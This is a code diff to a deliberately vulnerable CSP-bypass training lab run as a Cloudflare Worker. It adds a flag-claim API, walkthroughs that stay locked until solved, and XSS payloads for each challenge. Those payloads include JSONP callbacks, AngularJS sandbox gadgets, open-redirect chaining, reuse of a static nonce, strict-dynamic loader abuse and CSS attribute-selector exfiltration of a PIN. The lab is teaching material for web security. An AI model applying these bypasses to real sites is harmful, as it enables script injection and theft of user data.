@@ -111,7 +111,6 @@ async function addLeak(entry) {
   const s = await getState();
   s.leaks.push(entry);
   if (s.leaks.length > 200) s.leaks = s.leaks.slice(-200);
-  if (entry.d === PIN) s.solved['13'] = true;
   await persistState();
 }
 
@@ -180,8 +179,16 @@ function qLink(cid, param, value, prefix = '') {
   return prefix + '/ch/' + cid + '/?' + param + '=' + encodeURIComponent(String(value));
 }
 
+function claimJs(cid) {
+  return (
+    "fetch('/api/claim',{method:'POST',headers:{'Content-Type':'application/json'}," +
+    "body:JSON.stringify({c:'" + String(cid) + "'})}).then(r=>r.json()).then(d=>alert(d.flag))"
+  );
+}
+
 function inst(opts) {
-  const parts = ['<p class="why">' + opts.why + '</p>'];
+  const whyHtml = '<p class="why">' + opts.why + '</p>';
+  const parts = [whyHtml];
   if (opts.steps) parts.push(ol(opts.steps));
   if (opts.payload !== undefined && opts.payload !== null) {
     let head = '<div class="payload-head"><span>' + esc(opts.payloadLabel || 'Payload') + '</span>';
@@ -193,7 +200,44 @@ function inst(opts) {
   }
   if (opts.note) parts.push('<div class="note">' + opts.note + '</div>');
   if (opts.extra) parts.push(opts.extra);
-  return parts.join('');
+  return { why: whyHtml, full: parts.join('') };
+}
+
+function lockedInstHint(cid) {
+  let body;
+  if (cid === '06' || cid === '08' || cid === '09') {
+    body = 'This challenge blocks inline scripts, but its JSONP endpoint runs attacker-chosen ' +
+      'callback code in this page. Load the allowed JSONP endpoint from this challenge with ' +
+      'a callback such as <code>alert</code> — the endpoint hands the flag to that callback (and ' +
+      'sets <code>document.cookie</code>) only for requests coming from this challenge page.';
+  } else if (cid === '13') {
+    body = 'No JavaScript is needed. Leak the secret PIN one digit at a time with CSS attribute ' +
+      'selectors and CDN requests. When the full 4-digit PIN reaches the leak log, the flag ' +
+      'is set in <code>document.cookie</code>.';
+  } else {
+    body = 'To capture the flag, get JavaScript execution in this challenge and call the lab claim ' +
+      'API with this challenge id. It returns the flag and sets the challenge-scoped ' +
+      '<code>flag</code> cookie:' + codeBlock(claimJs(cid));
+  }
+  return '<div class="locked-note"><strong>🔒 Solution locked.</strong> Submit the correct flag to unlock the full ' +
+    'step-by-step payload.</div><p class="hint">' + body + '</p>';
+}
+
+function flagCardHint(cid) {
+  if (cid === '13') {
+    return "Leak the full 4-digit PIN to the CDN <code>/leak</code> endpoint. The full leak sets " +
+      "this challenge's flag in <code>document.cookie</code>. Run <code>document.cookie</code> in the " +
+      'Console, then paste the flag below to verify it and mark the challenge solved.';
+  }
+  if (cid === '06' || cid === '08' || cid === '09') {
+    return 'Once your JSONP payload executes, the callback displays the flag and sets ' +
+      '<code>document.cookie</code>. Run <code>document.cookie</code> in the Console if needed, ' +
+      'then paste the flag below to verify it and mark the challenge solved.';
+  }
+  return 'The flag is not sent on page load. Once your exploit runs JavaScript in this page, have it ' +
+    'call <code>/api/claim</code> (<code>POST</code> JSON <code>&#123;"c":"' + esc(cid) + '"&#125;</code>) — ' +
+    'the response contains the flag and sets <code>document.cookie</code>. Run <code>document.cookie</code> ' +
+    'in the Console, then paste the flag below to verify it and mark the challenge solved.';
 }
 
 async function shell(o) {
@@ -201,6 +245,22 @@ async function shell(o) {
   const bannerHidden = solved ? '' : ' hidden';
   const pillCls = solved ? 'pill solved' : 'pill';
   const pillText = solved ? 'SOLVED ✅' : 'Not solved';
+  let instBody = o.instHtml;
+  let instSummary = 'Show Inst';
+  let instCls = 'inst card';
+  if (o.instHtml && typeof o.instHtml === 'object') {
+    if (solved) {
+      instBody = o.instHtml.full;
+    } else {
+      instBody = o.instHtml.why + lockedInstHint(o.cid);
+      instSummary = 'Show Inst (locked 🔒)';
+      instCls = 'inst card locked';
+    }
+  }
+  const bannerText = solved
+    ? '✅ Solved — nice work! Show Inst contains the full explanation and payload.'
+    : '✅ Solved — nice work! Reload to unlock the full Show Inst.';
+  const flagHint = flagCardHint(o.cid);
   return `<!doctype html>
 <html lang="en">
 <head>
@@ -230,11 +290,11 @@ ${o.headScripts || ''}
       <span>${esc(o.policyLabel || 'Policy enforced on this page')}</span>
       <pre>${esc(o.policyDisplay)}</pre>
     </div>
-    <div id="solved-banner" class="solved-banner"${bannerHidden}>✅ Solved — nice work! Open <b>Show Inst</b> to check the explanation and make sure you know why.</div>
+    <div id="solved-banner" class="solved-banner"${bannerHidden}>${bannerText}</div>
   </section>
-  <details class="inst card">
-    <summary>Show Inst</summary>
-    <div class="inst-body">${o.instHtml}</div>
+  <details class="${instCls}">
+    <summary>${instSummary}</summary>
+    <div class="inst-body">${instBody}</div>
   </details>
   <section class="app card">
     <div class="app-bar"><span class="dot"></span><span>Target app</span><span class="url">/ch/${esc(o.cid)}/</span></div>
@@ -242,8 +302,7 @@ ${o.headScripts || ''}
   </section>
   <section class="card flag-card" id="flag-card">
     <h2>🚩 Capture the flag</h2>
-    <p class="hint">This challenge stores its flag in <code>document.cookie</code>. Open DevTools → Console, run
-    <code>document.cookie</code>, then paste the flag below to verify it and mark the challenge solved.</p>
+    <p class="hint">${flagHint}</p>
     <form id="flag-form" class="lab-form flag-form" data-cid="${esc(o.cid)}">
       <label for="flag-input">Challenge ${esc(o.cid)} flag (format <code>401EG&#123;...&#125;</code>)</label>
       <div class="row">
@@ -279,20 +338,8 @@ function cdnOrigin(url, env) {
   if (host === 'localhost' || host === '127.0.0.1') {
     return url.protocol + '//' + host + ':8789';
   }
-  if (host.endsWith('.workers.dev')) {
-    // <worker>.<subdomain>.workers.dev -> <worker>-cdn.<subdomain>.workers.dev
-    const labels = host.split('.');
-    return url.protocol + '//' + labels[0] + '-cdn.' + labels.slice(1).join('.');
-  }
-  if (host.endsWith('.pages.dev')) {
-    // Production: <project>.pages.dev. Preview: <hash>.<project>.pages.dev.
-    let labels = host.slice(0, -'.pages.dev'.length).split('.');
-    if (labels.length > 1) labels = labels.slice(1);
-    const proj = labels.join('.');
-    if (proj.endsWith('-cdn')) return 'https://' + proj + '.pages.dev';
-    return 'https://' + proj + '-cdn.pages.dev';
-  }
-  return 'https://csp-bypass-lab-cdn.pages.dev';
+  // Production: the fake CDN is served on its own custom domain (see wrangler.cdn.toml).
+  return 'https://cdn.csp.egyptorigin.com';
 }
 
 // ---------------------------------------------------------------------------
@@ -302,19 +349,19 @@ function cdnOrigin(url, env) {
 async function build_01(params, url, env) {
   const q = first(params, 'q');
   const policy = "default-src 'self'; script-src 'none'; img-src 'self'; connect-src 'self'";
-  const payload = "<script>win()</script>";
+  const payload = '<script>' + claimJs('01') + '</script>';
   const instHtml = inst({
     why: 'The policy is sent as <code>Content-Security-Policy-<b>Report-Only</b></code>. Browsers only ' +
       '<i>report</i> violations to the console/report-uri — they <b>never block anything</b>. Teams enable ' +
       'Report-Only while testing a policy and sometimes ship it to production by mistake.',
     steps: [
       'Look at the policy line: the header name ends with <code>-Report-Only</code>.',
-      'Fire any ordinary inline XSS payload. It executes normally, even though the console shows a CSP violation report.',
+      'Fire any ordinary inline XSS payload that claims the flag with <code>/api/claim</code>. It executes normally, even though the console shows a CSP violation report.',
     ],
     payload,
     tryUrl: qLink('01', 'q', payload),
     note: 'Open DevTools → Console after clicking: you will see a violation <i>report</i> for the inline script, ' +
-      'but the alert already fired. Report-Only is telemetry, not enforcement.',
+      'but the flag alert already fired and <code>document.cookie</code> now holds the flag. Report-Only is telemetry, not enforcement.',
   });
   const target = echoTarget(q, '', '01');
   const body = await shell({
@@ -331,19 +378,20 @@ async function build_01(params, url, env) {
 async function build_02(params, url, env) {
   const q = first(params, 'q');
   const policy = "default-src 'self'; script-src 'self' 'unsafe-inline'; img-src 'self'; connect-src 'self'";
-  const payload = '<script>win()</script>';
+  const payload = '<script>' + claimJs('02') + '</script>';
   const instHtml = inst({
     why: "<code>script-src</code> contains <code>'unsafe-inline'</code> and there is <b>no nonce, hash or " +
       "<code>'strict-dynamic'</code></b> in the policy. Inline scripts and inline event handlers are allowed.",
     steps: [
       "Confirm the policy says <code>'unsafe-inline'</code> and has no nonce/hash/strict-dynamic.",
-      'Inject a plain inline script (or an event handler such as <code>&lt;img src=x onerror="win()"&gt;</code>).',
+      'Inject a plain inline script that calls <code>/api/claim</code> (or an inline event handler such as ' +
+        '<code>&lt;img src=x onerror="…"&gt;</code>).',
     ],
     payload,
     tryUrl: qLink('02', 'q', payload),
     note: "CTF trap: if the policy also contained a <code>'nonce-…'</code>, a hash, or <code>'strict-dynamic'</code>, " +
       "browsers would <b>silently ignore</b> <code>'unsafe-inline'</code>. Always check for a nonce first. " +
-      'Other inline vectors: <code>&lt;img src=x onerror="win()"&gt;</code>, <code>&lt;svg onload=win()&gt;</code>.',
+      'Other inline vectors: <code>&lt;img src=x onerror="…"&gt;</code>, <code>&lt;svg onload=…&gt;</code>.',
   });
   const target = echoTarget(q, '', '02');
   const body = await shell({
@@ -360,7 +408,7 @@ async function build_02(params, url, env) {
 async function build_03(params, url, env) {
   const name = first(params, 'name');
   const policy = "default-src 'self'; script-src 'self'; img-src 'self'; connect-src 'self'";
-  const payload = '"><script>win()</script>';
+  const payload = '"><script>' + claimJs('03') + '</script>';
   const instHtml = inst({
     why: 'A CSP delivered in <code>&lt;meta http-equiv="Content-Security-Policy"&gt;</code> only applies to ' +
       'content the browser parses <b>after</b> that meta tag. This app prints your name into ' +
@@ -405,9 +453,9 @@ async function build_03(params, url, env) {
 async function build_04(params, url, env) {
   const code = first(params, 'code');
   const policy = "default-src 'self'; script-src 'self' 'unsafe-eval'; img-src 'self'; connect-src 'self'";
-  const payload = 'win()';
+  const payload = claimJs('04') + ';';
   const instHtml = inst({
-    why: "Inline <code>&lt;script&gt;win()&lt;/script&gt;</code> is blocked (no <code>'unsafe-inline'</code>), but " +
+    why: "Inline <code>&lt;script&gt;</code> tags are blocked (no <code>'unsafe-inline'</code>), but " +
       "<code>script-src</code> allows <code>'unsafe-eval'</code>. This app has a debug calculator that passes the " +
       '<code>?code=</code> parameter straight to <code>eval()</code>.',
     steps: [
@@ -417,7 +465,7 @@ async function build_04(params, url, env) {
     ],
     payload,
     tryUrl: qLink('04', 'code', payload),
-    note: "Alternatives that also work here: <code>Function('win()')()</code>, <code>setTimeout('win()', 0)</code>, " +
+    note: "Alternatives that also work here: <code>Function(\"…\")()</code>, <code>setTimeout(\"…\", 0)</code>, " +
       "<code>eval(atob('…'))</code>. On a page without <code>'unsafe-eval'</code>, those calls throw a CSP error. " +
       'Also note: this challenge has no HTML injection at all — CSP only restricts execution, it does not fix ' +
       'dangerous sinks like eval.',
@@ -444,7 +492,7 @@ async function build_04(params, url, env) {
 async function build_05(params, url, env) {
   const q = first(params, 'q');
   const policy = "default-src 'self'; script-src 'self' data:; img-src 'self'; connect-src 'self'";
-  const payload = '<script src="data:text/javascript,win()"></script>';
+  const payload = '<script src="data:text/javascript,' + claimJs('05') + '"></script>';
   const instHtml = inst({
     why: "<code>script-src</code> includes the scheme <code>data:</code>. That means a script element may load its " +
       "entire code from a <code>data:</code> URL, which is attacker-controlled.",
@@ -475,7 +523,7 @@ async function build_06(params, url, env) {
   const q = first(params, 'q');
   const CDN = cdnOrigin(url, env);
   const policy = "default-src 'self'; script-src 'self' " + CDN + "; img-src 'self'; connect-src 'self'";
-  const payload = '<script src="' + CDN + '/jsonp?callback=win"></script>';
+  const payload = '<script src="' + CDN + '/jsonp?callback=alert"></script>';
   const instHtml = inst({
     why: 'The host allowlist includes the third-party CDN <code>' + esc(CDN) + '</code>. That CDN exposes a ' +
       'JSONP endpoint (<code>/jsonp?callback=NAME</code>) that wraps its JSON in an arbitrary JavaScript ' +
@@ -485,7 +533,7 @@ async function build_06(params, url, env) {
         'analytics, user content).',
       'Load the allowlisted origin directly (the lab CDN lists its endpoints) and find <code>/jsonp?callback=</code>.',
       'Inject a script tag pointing at the JSONP URL. The browser sees a script from an allowed host and runs it; ' +
-        'the response calls <code>win({...})</code>.',
+        'the response calls your callback with the flag when requested from this challenge page.',
     ],
     payload,
     tryUrl: qLink('06', 'q', payload),
@@ -512,7 +560,7 @@ async function build_07(params, url, env) {
   const CDN = cdnOrigin(url, env);
   const policy = "script-src 'self' " + CDN + " 'unsafe-eval'; img-src 'self'; connect-src 'self'";
   const payload = '<script src="' + CDN + '/angular.min.js"></script>\n' +
-    '<div ng-app>{{constructor.constructor(\'win()\')()}}</div>';
+    '<div ng-app>{{constructor.constructor("' + claimJs('07') + '")()}}</div>';
   const instHtml = inst({
     why: 'The allowlist trusts the CDN at <code>' + esc(CDN) + '</code>, and that CDN hosts <b>AngularJS 1.6.9</b> ' +
       '(<code>/angular.min.js</code>). Any HTML you inject is compiled by Angular if it lands in an ' +
@@ -524,9 +572,9 @@ async function build_07(params, url, env) {
       'Notice the app does not load Angular itself — but the CDN hosts it and the security policy trusts the CDN.',
       'Inject a script tag loading Angular from the CDN, plus an <code>ng-app</code> element containing an Angular ' +
         'expression. Both are part of the initial HTML parse, so Angular bootstraps on DOMContentLoaded.',
-      'The expression <code>{{constructor.constructor(\'win()\')()}}</code> evaluates in the Angular scope: ' +
+      'The expression <code>{{constructor.constructor("…")()}}</code> evaluates in the Angular scope: ' +
         '<code>constructor</code> resolves to Object, its <code>constructor</code> is Function, and calling it with ' +
-        'a string executes that JavaScript.',
+        'a string executes that JavaScript — here the string calls <code>/api/claim</code>.',
     ],
     payload,
     tryUrl: qLink('07', 'q', payload),
@@ -551,8 +599,8 @@ async function build_08(params, url, env) {
   const q = first(params, 'q');
   const APP = url.origin;
   const policy = 'default-src \'self\'; script-src ' + APP + '/trusted/; img-src \'self\'; connect-src \'self\'';
-  const payload = '<script src="/trusted/go?to=/api/jsonp?callback=win"></script>';
-  const blocked = '<script src="/api/jsonp?callback=win"></script>';
+  const payload = '<script src="/trusted/go?to=/api/jsonp?callback=alert"></script>';
+  const blocked = '<script src="/api/jsonp?callback=alert"></script>';
   const instHtml = inst({
     why: '<code>script-src</code> only allows script URLs whose path starts with <code>/trusted/</code> on this origin ' +
       '(a path-based allowlist). The same origin also has a JSONP endpoint at <code>/api/jsonp</code>, but that ' +
@@ -564,10 +612,10 @@ async function build_08(params, url, env) {
       'Try the obvious same-origin JSONP payload directly — the browser blocks it because <code>/api/jsonp</code> is ' +
         'not under the allowed path <code>/trusted/</code>.',
       'Find something under the allowed path that the server can be told to redirect to a different path: the open ' +
-        'redirect <code>/trusted/go?to=/api/jsonp?callback=win</code>.',
+        'redirect <code>/trusted/go?to=/api/jsonp?callback=alert</code>.',
       'Inject a script whose src is the allowed redirect URL. The initial request matches the path allowlist; after ' +
-        'the 302 to <code>/api/jsonp?callback=win</code>, the redirect target is same-origin so it passes and the JSONP ' +
-        'response executes.',
+        'the 302 to <code>/api/jsonp?callback=alert</code>, the redirect target is same-origin so it passes and the JSONP ' +
+        'response executes with the flag.',
     ],
     payload,
     tryUrl: qLink('08', 'q', payload),
@@ -592,7 +640,7 @@ async function build_08(params, url, env) {
 async function build_09(params, url, env) {
   const q = first(params, 'q');
   const policy = "default-src 'self'; script-src 'self'; img-src 'self'; connect-src 'self'";
-  const payload = '<script src="/api/jsonp?callback=win"></script>';
+  const payload = '<script src="/api/jsonp?callback=alert"></script>';
   const instHtml = inst({
     why: "<code>script-src 'self'</code> allows any script URL on the same origin. That is much broader than “my " +
       'static bundle”: it includes every same-origin endpoint that can be made to return JavaScript. This app ' +
@@ -601,13 +649,14 @@ async function build_09(params, url, env) {
       '‘self’ means the whole origin, including APIs, uploads and dynamic routes.',
       'Find a same-origin endpoint that returns attacker-influenced JavaScript — here the JSONP callback is ' +
         'reflected into the response.',
-      'Inject a script tag pointing at that same-origin URL; the callback runs in the page origin.',
+      'Inject a script tag pointing at that same-origin URL; the callback runs in the page origin and the ' +
+        "challenge page's JSONP response hands back the flag.",
     ],
     payload,
     tryUrl: qLink('09', 'q', payload),
     note: 'Other common \'self\' bypasses: JSONP APIs, user-uploaded files served with a JS-ish MIME type when ' +
       '<code>X-Content-Type-Options: nosniff</code> is missing, and same-origin scripts with gadgets. ' +
-      'Try <code>?callback=alert</code> to pass the JSON straight into alert.',
+      'Try <code>?callback=console.log</code> to log the response in the console as well.',
   });
   const target = echoTarget(q, '', '09');
   const body = await shell({
@@ -671,7 +720,7 @@ async function build_10(params, url, env) {
 async function build_11(params, url, env) {
   const q = first(params, 'q');
   const policy = "script-src 'nonce-" + STATIC_NONCE + "' 'strict-dynamic'; img-src 'self'; connect-src 'self'";
-  const payload = '<script nonce="' + STATIC_NONCE + '">win()</script>';
+  const payload = '<script nonce="' + STATIC_NONCE + '">' + claimJs('11') + '</script>';
   const instHtml = inst({
     why: 'The policy looks strong: nonce + <code>\'strict-dynamic\'</code>. But the nonce value is ' +
       '<b>hardcoded and identical on every response</b> (check with the command below). A nonce only prevents ' +
@@ -718,7 +767,7 @@ async function build_12(params, url, env) {
       "happens inside a nonce'd trusted script, <code>'strict-dynamic'</code> lets the new script load from " +
       '<i>any</i> origin — including the CDN.',
     steps: [
-      'Confirm that straightforward HTML injection is dead: an inline <code>&lt;script&gt;win()&lt;/script&gt;</code> ' +
+      'Confirm that straightforward HTML injection is dead: an inline <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> ' +
         'in the search box is blocked because it has no valid nonce (and you cannot predict the per-response nonce).',
       'Read the trusted scripts on the page. The widget loader is nonce’d and turns the <code>widget</code> query ' +
         'parameter into a script tag — a classic trusted-loader gadget.',
@@ -729,8 +778,8 @@ async function build_12(params, url, env) {
     tryUrl: qLink('12', 'widget', attackWidget),
     tryLabel: 'Run widget payload',
     extra: '<div class="payload-head"><span>What fails (inline HTML injection, no nonce)</span>' +
-      '<a class="btn" href="' + esc(qLink('12', 'q', '<script>win()</script>')) + '">Try inline XSS (blocked ❌)</a>' +
-      '</div>' + codeBlock('<script>win()</script>'),
+      '<a class="btn" href="' + esc(qLink('12', 'q', '<script>alert(1)</script>')) + '">Try inline XSS (blocked ❌)</a>' +
+      '</div>' + codeBlock('<script>alert(1)</script>'),
     note: 'Lesson: under strict-dynamic, stop looking for weak host allowlists. Find a nonce\'d/hash\'d script that ' +
       'creates scripts, injects HTML that runs scripts, or evaluates attacker data (DOM XSS gadgets, loaders, ' +
       'third-party widget bootstraps). The trust flows from the nonce\'d script. Also: never let a trusted loader ' +
@@ -789,7 +838,8 @@ async function build_13(params, url, env) {
         'attribute. Only the matching rule fires, so exactly one <code>/leak?d=&lt;digit&gt;</code> request appears.',
       'Read the leaked <code>d</code> value — that is the first digit. Use the generator snippet below with that ' +
         'prefix to build the next round (rules for <code>40</code>…<code>49</code>), submit it, and see which one hits.',
-      'Repeat for each digit. When your prefix reaches all 4 digits and leaks the full PIN, the lab marks Challenge 13 SOLVED.',
+      'Repeat for each digit. When your prefix reaches all 4 digits and leaks the full PIN, the flag is ' +
+        'written to <code>document.cookie</code> — run it in the Console and submit the flag to mark the challenge solved.',
     ],
     payload: round1,
     payloadLabel: 'Round 1 payload (guesses the first digit 0–9)',
@@ -924,15 +974,15 @@ async function buildDashboard(APP, CDN) {
     <ul class="kbd-list">
       <li>Open a challenge, then either type/paste a payload into the target app's form or click the
       <b>Run this payload</b> button inside <b>Show Inst</b>.</li>
-      <li>Exploit payloads call <code>win()</code>, a small lab helper that beacons the server and then pops an alert.
-      In a real target you would use <code>alert(document.domain)</code>, cookie theft, etc.</li>
-      <li>When the beacon arrives, the challenge flips to <b>SOLVED ✅</b> automatically. Use
+      <li>Exploit payloads run in the challenge page: JS payloads call the lab claim API to receive the
+      hidden flag and set the challenge-scoped <code>flag</code> cookie. In a real target you would use
+      <code>alert(document.domain)</code>, cookie theft, etc.</li>
+      <li>On success the flag is shown in an alert and/or stored in <code>document.cookie</code>. Run
+      <code>document.cookie</code> in the Console, paste the flag into <b>Capture the flag</b>, and submit it to
+      mark the challenge <b>SOLVED ✅</b>. <b>Show Inst</b> stays locked until the flag is submitted. Use
       <a href="/api/reset">Reset progress</a> to start over.</li>
-      <li>Each challenge also sets a leetspeak joke flag in <code>document.cookie</code>. Run
-      <code>document.cookie</code> in the Console, then submit it in the <b>Capture the flag</b> card —
-      correct flags are verified by <code>/api/check</code> and mark the challenge solved.</li>
-      <li>Challenge 13 is blind CSS exfiltration: it is solved when your CSS leaks the full 4-digit secret PIN to the
-      CDN. Sneak a look at the <a href="/leaks">leak log</a> while you iterate.</li>
+      <li>Challenge 13 is blind CSS exfiltration: leaking the full 4-digit secret PIN to the CDN sets the flag
+      cookie. Sneak a look at the <a href="/leaks">leak log</a> while you iterate, then submit the flag.</li>
       <li>Keep DevTools open on the Console tab while testing — blocked loads show the exact CSP directive that refused them.</li>
     </ul>
   </section>
@@ -979,7 +1029,7 @@ async function buildDashboard(APP, CDN) {
     K1nd R3gards Hack3rs
   </section>
 
-  <p class="footer-note">Abdelrahim@401-EG  · app ${esc(APP)} · fake CDN https://cdn.csp.egyptorigin.com · <a href="/api/reset">Reset progress</a></p>
+  <p class="footer-note">Abdelrahim@401-EG  · app ${esc(APP)} · fake CDN ${esc(CDN)} · <a href="/api/reset">Reset progress</a></p>
 </main>
 <script src="/static/lab.js"></script>
 </body>
@@ -1106,6 +1156,21 @@ function redirectResponse(location, status = 302) {
   });
 }
 
+function refererPath(request) {
+  const ref = request.headers.get('Referer');
+  if (!ref) return '';
+  try { return new URL(ref).pathname; } catch (e) { return ''; }
+}
+
+function jsonpJsResponse(cb, payload, flag, cid) {
+  let prefix = '';
+  if (flag && cid) {
+    const cookie = 'flag=' + flag + '; Path=/ch/' + cid + '/; SameSite=Lax';
+    prefix = 'document.cookie=' + JSON.stringify(cookie) + ';';
+  }
+  return prefix + cb + '(' + JSON.stringify(payload) + ');\n';
+}
+
 function noContent() {
   return new Response(null, { status: 204 });
 }
@@ -1172,17 +1237,38 @@ async function route(request, env, url) {
     if (correct) await markSolved(cid);
     return jsonResponse({ correct });
   }
-  if (path === '/api/win') {
-    const cid = first(params, 'c');
-    if (Object.prototype.hasOwnProperty.call(BUILDERS, cid)) {
-      await markSolved(cid);
+  if (path === '/api/claim') {
+    if (request.method !== 'POST') {
+      return new Response(JSON.stringify({ error: 'POST required' }), {
+        status: 405,
+        headers: baseHeaders({ Allow: 'POST', 'Content-Type': 'application/json; charset=utf-8' }),
+      });
     }
-    return gifResponse();
+    const ct = (request.headers.get('Content-Type') || '').split(';', 1)[0].trim().toLowerCase();
+    let body = null;
+    try { body = await request.json(); } catch (e) {}
+    const cid = body && typeof body.c === 'string' ? body.c : '';
+    const valid = ct === 'application/json' &&
+      Object.prototype.hasOwnProperty.call(FLAGS, cid) &&
+      refererPath(request) === '/ch/' + cid + '/';
+    if (!valid) {
+      return jsonResponse({ error: 'claim must be a POST from the matching challenge page' }, 403);
+    }
+    const flag = FLAGS[cid];
+    return new Response(JSON.stringify({ flag }), {
+      status: 200,
+      headers: baseHeaders({
+        'Content-Type': 'application/json; charset=utf-8',
+        'Set-Cookie': 'flag=' + flag + '; Path=/ch/' + cid + '/; SameSite=Lax',
+      }),
+    });
   }
   if (path === '/api/leak') {
     const d = first(params, 'd');
     await addLeak({ time: Date.now() / 1000, query: rawQuery, d });
-    return gifResponse();
+    const headers = { 'Content-Type': 'image/gif' };
+    if (d === PIN) headers['Set-Cookie'] = 'flag=' + FLAGS['13'] + '; Path=/ch/13/; SameSite=Lax';
+    return new Response(GIF, { status: 200, headers: baseHeaders(headers) });
   }
   if (path === '/api/reset') {
     await resetState();
@@ -1193,12 +1279,18 @@ async function route(request, env, url) {
     if (!JSONP_CALLBACK_RE.test(cb)) {
       return jsResponse('/* callback must be a simple JS identifier */', 400);
     }
+    const ref = refererPath(request);
+    const jsonpCid = ref === '/ch/08/' ? '08' : ref === '/ch/09/' ? '09' : null;
+    if (jsonpCid) {
+      const flag = FLAGS[jsonpCid];
+      return jsResponse(jsonpJsResponse(cb, flag, flag, jsonpCid));
+    }
     const payload = {
       endpoint: '/api/jsonp',
       ok: true,
       hint: 'same-origin JSONP callback executed in the page origin',
     };
-    return jsResponse(cb + '(' + JSON.stringify(payload) + ');\n');
+    return jsResponse(jsonpJsResponse(cb, payload));
   }
   if (path === '/leaks') {
     return htmlResponse(await buildLeaksPage(CDN));
@@ -1232,7 +1324,7 @@ async function route(request, env, url) {
     const cid = m[1];
     const out = await BUILDERS[cid](params, url, env);
     const headers = Object.assign({}, out.headers, {
-      'Set-Cookie': 'flag=' + FLAGS[cid] + '; Path=/ch/' + cid + '/; SameSite=Lax',
+      'Referrer-Policy': 'unsafe-url',
     });
     return htmlResponse(out.body, 200, headers);
   }
@@ -1243,14 +1335,22 @@ async function route(request, env, url) {
 export default {
   async fetch(request, env, ctx) {
     const method = request.method;
-    if (method !== 'GET' && method !== 'HEAD') {
+    if (method !== 'GET' && method !== 'HEAD' && method !== 'POST') {
       return new Response('Method Not Allowed', {
         status: 405,
-        headers: { Allow: 'GET, HEAD', 'Cache-Control': 'no-store' },
+        headers: { Allow: 'GET, HEAD, POST', 'Cache-Control': 'no-store' },
       });
     }
     const url = new URL(request.url);
-    let res = await route(request, env, url);
+    let res;
+    if (method === 'POST' && url.pathname !== '/api/claim') {
+      res = new Response('Method Not Allowed', {
+        status: 405,
+        headers: { Allow: 'GET, HEAD', 'Cache-Control': 'no-store' },
+      });
+    } else {
+      res = await route(request, env, url);
+    }
     if (method === 'HEAD') {
       res = new Response(null, { status: res.status, statusText: res.statusText, headers: res.headers });
     }
